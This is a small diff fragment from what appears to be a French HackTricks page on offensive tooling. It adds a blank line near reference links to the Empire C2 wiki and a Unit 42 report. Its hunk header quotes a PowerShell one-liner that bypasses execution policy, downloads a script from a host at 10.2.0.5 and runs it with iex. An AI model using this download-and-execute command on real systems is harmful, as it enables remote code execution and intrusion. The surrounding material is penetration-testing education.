@@ -585,4 +585,5 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 - [26] [Wiki Empire](https://bc-security.gitbook.io/empire-wiki/)
 - [27] [multi_generate_agent | Wiki Empire](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
 - [28] [Unit 42 - La campagne Blinder Tunnel cible les infrastructures irakiennes](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+
 {{#include ../../banners/hacktricks-training.md}}
